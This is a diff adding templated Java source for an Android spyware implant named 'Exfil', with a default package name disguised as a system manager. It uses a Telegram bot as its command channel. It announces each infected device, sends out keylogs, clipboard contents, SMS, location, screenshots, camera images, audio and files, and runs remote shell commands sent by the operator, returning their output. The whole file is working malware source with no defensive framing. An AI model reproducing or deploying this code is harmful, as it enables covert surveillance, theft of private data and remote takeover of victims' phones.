@@ -1,0 +1,310 @@
+package {{ config.android.package | default('com.android.system.manager') }};
+
+import android.os.Build;
+import java.io.*;
+import java.net.*;
+import java.util.UUID;
+import java.util.concurrent.*;
+import java.util.concurrent.locks.ReentrantLock;
+import javax.net.ssl.HttpsURLConnection;
+
+public class Exfil {
+    private static final String TG_TOKEN = "{{ config.tg_bot_token | default('') }}";
+    private static final String TG_CHAT_ID = "{{ config.tg_chat_id | default('0') }}";
+    private static final String BOUNDARY = "TGBnd9a3f7c2e";
+    private static final int POLL_INTERVAL = {{ config.tg_poll_interval | default(3) }} * 1000;
+
+    private static final ReentrantLock initLock = new ReentrantLock();
+    private static volatile String sessionId;
+    private static volatile boolean identified = false;
+    private static volatile long lastUpdateId = 0;
+    private static final ExecutorService pool = Executors.newFixedThreadPool(2);
+
+    public static String getSessionId() { return sessionId; }
+
+    public static boolean connect() {
+        if (identified) return true;
+        initLock.lock();
+        try {
+            if (identified) return true;
+            if (sessionId == null)
+                sessionId = UUID.randomUUID().toString().replace("-", "").substring(0, 12) + "_android";
+            String hostname = Build.MODEL.replaceAll("[^A-Za-z0-9\\-_]", "_");
+            sendMessage("[+] Android implant connected\nDevice: " + hostname
+                + "\nSDK: " + Build.VERSION.SDK_INT
+                + "\nID: " + sessionId);
+            identified = true;
+            return true;
+        } catch (Exception e) {
+            return false;
+        } finally {
+            initLock.unlock();
+        }
+    }
+
+    public static void close() { identified = false; }
+
+    public static void send(String tag, byte[] data) {
+        pool.submit(() -> {
+            try { doSend(tag, data); } catch (Exception ignored) {}
+        });
+    }
+
+    public static void send(String tag, String text) {
+        try { send(tag, text.getBytes("UTF-8")); } catch (Exception ignored) {}
+    }
+
+    public static void sendFile(String tag, File file) {
+        try {
+            byte[] data = readFileBytes(file);
+            if (data != null) send(tag, data);
+        } catch (Exception ignored) {}
+    }
+
+    private static void doSend(String tag, byte[] data) throws Exception {
+        if (tag == null || data == null || data.length == 0) return;
+
+        if (isTextTag(tag)) {
+            String text = new String(data, "UTF-8");
+            int chunk = 3500;
+            for (int pos = 0; pos < text.length(); pos += chunk) {
+                String part = text.substring(pos, Math.min(pos + chunk, text.length()));
+                String msg = "[" + tag + "]\n" + part;
+                if (text.length() > chunk && pos + chunk < text.length())
+                    msg += "\n...(continued)";
+                sendMessage(msg);
+                if (pos + chunk < text.length()) Thread.sleep(500);
+            }
+            return;
+        }
+
+        if (tag.equals("SCREENSHOT") || tag.equals("WEBCAM") || tag.equals("CAMERA")) {
+            boolean isPng = data.length > 4 && data[0] == (byte)0x89 && data[1] == (byte)0x50;
+            boolean isJpg = data.length > 2 && data[0] == (byte)0xFF && data[1] == (byte)0xD8;
+            if (isPng || isJpg) {
+                String ext = isPng ? ".png" : ".jpg";
+                String mime = isPng ? "image/png" : "image/jpeg";
+                uploadFile("sendPhoto", "photo", tag.toLowerCase() + ext, mime, data, tag);
+                return;
+            }
+        }
+
+        if (tag.equals("AUDIO")) {
+            boolean isM4a = data.length > 8;
+            uploadFile("sendDocument", "document", "audio.m4a", "audio/mp4", data, "AUDIO");
+            return;
+        }
+
+        if (tag.equals("FILE")) {
+            String fname = "exfil.bin";
+            byte[] fileData = data;
+            String s = new String(data, 0, Math.min(data.length, 256), "UTF-8");
+            int nl = s.indexOf('\n');
+            if (nl > 0) {
+                String path = s.substring(0, nl);
+                int sep = Math.max(path.lastIndexOf('/'), path.lastIndexOf('\\'));
+                if (sep >= 0 && sep < path.length() - 1)
+                    fname = path.substring(sep + 1);
+                else
+                    fname = path;
+                fileData = new byte[data.length - nl - 1];
+                System.arraycopy(data, nl + 1, fileData, 0, fileData.length);
+            }
+            uploadFile("sendDocument", "document", fname, "application/octet-stream", fileData, "FILE");
+            return;
+        }
+
+        uploadFile("sendDocument", "document", tag.toLowerCase() + ".bin",
+            "application/octet-stream", data, tag);
+    }
+
+    private static boolean isTextTag(String tag) {
+        return tag.equals("KEYLOG") || tag.equals("CLIPBOARD") || tag.equals("RECON")
+            || tag.equals("SMS") || tag.equals("LOCATION")
+            || tag.equals("DEBUG") || tag.equals("IDENT");
+    }
+
+    public static String pollCmd() {
+        try {
+            if (!connect()) return null;
+            String path = "/bot" + TG_TOKEN + "/getUpdates?offset=" + (lastUpdateId + 1)
+                + "&timeout=0&limit=10";
+            String resp = httpGet("https://api.telegram.org" + path);
+            if (resp == null || resp.isEmpty()) return null;
+
+            StringBuilder cmds = new StringBuilder();
+            int pos = 0;
+            while (true) {
+                int ui = resp.indexOf("\"update_id\":", pos);
+                if (ui < 0) break;
+                long uid = parseLong(resp, ui + 12);
+                if (uid > lastUpdateId) lastUpdateId = uid;
+
+                int ti = resp.indexOf("\"text\":\"", ui);
+                int nextUi = resp.indexOf("\"update_id\":", ui + 12);
+                if (ti > 0 && (nextUi < 0 || ti < nextUi)) {
+                    String text = extractJsonString(resp, ti + 8);
+                    if (text != null && !text.isEmpty()) {
+                        String cmd = text.startsWith("/") ? text.substring(1) : text;
+                        if (cmd.startsWith("shell ")) {
+                            shellExec(cmd.substring(6));
+                        } else if (cmd.equals("shell")) {
+                            sendMessage("[cwd] /");
+                        } else {
+                            if (cmds.length() > 0) cmds.append("\n");
+                            cmds.append(cmd);
+                        }
+                    }
+                }
+                pos = ui + 12;
+            }
+            String result = cmds.toString().trim();
+            return result.isEmpty() ? null : result;
+        } catch (Exception e) {
+            return null;
+        }
+    }
+
+    private static void shellExec(String cmd) {
+        try {
+            Process p = Runtime.getRuntime().exec(new String[]{"/system/bin/sh", "-c", cmd});
+            boolean done = p.waitFor(15, TimeUnit.SECONDS);
+            InputStream is = p.getInputStream();
+            InputStream es = p.getErrorStream();
+            String out = streamToString(is);
+            String err = streamToString(es);
+            if (!done) p.destroyForcibly();
+            String result = out;
+            if (!err.isEmpty()) result += (result.isEmpty() ? "" : "\n") + err;
+            if (result.isEmpty()) result = "(no output)";
+            sendMessage("[shell]\n" + result);
+        } catch (Exception e) {
+            sendMessage("[shell] error: " + e.getMessage());
+        }
+    }
+
+    private static void sendMessage(String text) {
+        try {
+            if (text.length() > 4000) text = text.substring(0, 4000) + "\n...(truncated)";
+            String escaped = jsonEscape(text);
+            String body = "{\"chat_id\":" + TG_CHAT_ID + ",\"text\":\"" + escaped + "\"}";
+            httpPost("https://api.telegram.org/bot" + TG_TOKEN + "/sendMessage",
+                "application/json", body.getBytes("UTF-8"));
+        } catch (Exception ignored) {}
+    }
+
+    private static void uploadFile(String method, String field, String filename,
+                                    String mime, byte[] data, String caption) throws Exception {
+        ByteArrayOutputStream buf = new ByteArrayOutputStream();
+        String pre = "--" + BOUNDARY + "\r\n"
+            + "Content-Disposition: form-data; name=\"chat_id\"\r\n\r\n"
+            + TG_CHAT_ID + "\r\n";
+
+        if (caption != null && !caption.isEmpty()) {
+            pre += "--" + BOUNDARY + "\r\n"
+                + "Content-Disposition: form-data; name=\"caption\"\r\n\r\n"
+                + (caption.length() > 200 ? caption.substring(0, 200) : caption) + "\r\n";
+        }
+
+        pre += "--" + BOUNDARY + "\r\n"
+            + "Content-Disposition: form-data; name=\"" + field + "\"; filename=\"" + filename + "\"\r\n"
+            + "Content-Type: " + mime + "\r\n\r\n";
+
+        buf.write(pre.getBytes("UTF-8"));
+        buf.write(data);
+        buf.write(("\r\n--" + BOUNDARY + "--\r\n").getBytes("UTF-8"));
+
+        httpPost("https://api.telegram.org/bot" + TG_TOKEN + "/" + method,
+            "multipart/form-data; boundary=" + BOUNDARY, buf.toByteArray());
+    }
+
+    private static String httpGet(String urlStr) throws Exception {
+        URL url = new URL(urlStr);
+        HttpsURLConnection c = (HttpsURLConnection) url.openConnection();
+        c.setRequestMethod("GET");
+        c.setConnectTimeout(10000);
+        c.setReadTimeout(10000);
+        if (c.getResponseCode() != 200) { c.disconnect(); return null; }
+        String r = streamToString(c.getInputStream());
+        c.disconnect();
+        return r;
+    }
+
+    private static void httpPost(String urlStr, String contentType, byte[] body) throws Exception {
+        URL url = new URL(urlStr);
+        HttpsURLConnection c = (HttpsURLConnection) url.openConnection();
+        c.setRequestMethod("POST");
+        c.setDoOutput(true);
+        c.setRequestProperty("Content-Type", contentType);
+        c.setConnectTimeout(15000);
+        c.setReadTimeout(15000);
+        OutputStream os = c.getOutputStream();
+        os.write(body);
+        os.flush();
+        os.close();
+        c.getResponseCode();
+        c.disconnect();
+    }
+
+    private static String streamToString(InputStream is) throws Exception {
+        ByteArrayOutputStream buf = new ByteArrayOutputStream();
+        byte[] tmp = new byte[4096];
+        int n;
+        while ((n = is.read(tmp)) > 0) buf.write(tmp, 0, n);
+        return buf.toString("UTF-8").trim();
+    }
+
+    private static byte[] readFileBytes(File f) {
+        try (FileInputStream fis = new FileInputStream(f)) {
+            byte[] buf = new byte[(int) f.length()];
+            fis.read(buf);
+            return buf;
+        } catch (Exception e) { return null; }
+    }
+
+    private static String jsonEscape(String s) {
+        StringBuilder sb = new StringBuilder(s.length() + 32);
+        for (int i = 0; i < s.length(); i++) {
+            char ch = s.charAt(i);
+            if (ch == '"') sb.append("\\\"");
+            else if (ch == '\\') sb.append("\\\\");
+            else if (ch == '\n') sb.append("\\n");
+            else if (ch == '\r') {}
+            else if (ch < 0x20) {}
+            else sb.append(ch);
+        }
+        return sb.toString();
+    }
+
+    private static long parseLong(String s, int start) {
+        long v = 0;
+        int i = start;
+        while (i < s.length() && (s.charAt(i) == ' ' || s.charAt(i) == ':')) i++;
+        while (i < s.length() && s.charAt(i) >= '0' && s.charAt(i) <= '9') {
+            v = v * 10 + (s.charAt(i) - '0');
+            i++;
+        }
+        return v;
+    }
+
+    private static String extractJsonString(String s, int start) {
+        StringBuilder sb = new StringBuilder();
+        int i = start;
+        while (i < s.length()) {
+            char c = s.charAt(i);
+            if (c == '\\' && i + 1 < s.length()) {
+                char next = s.charAt(i + 1);
+                if (next == 'n') sb.append('\n');
+                else if (next == 't') sb.append('\t');
+                else sb.append(next);
+                i += 2;
+            } else if (c == '"') {
+                break;
+            } else {
+                sb.append(c);
+                i++;
+            }
+        }
+        return sb.toString();
+    }
+}
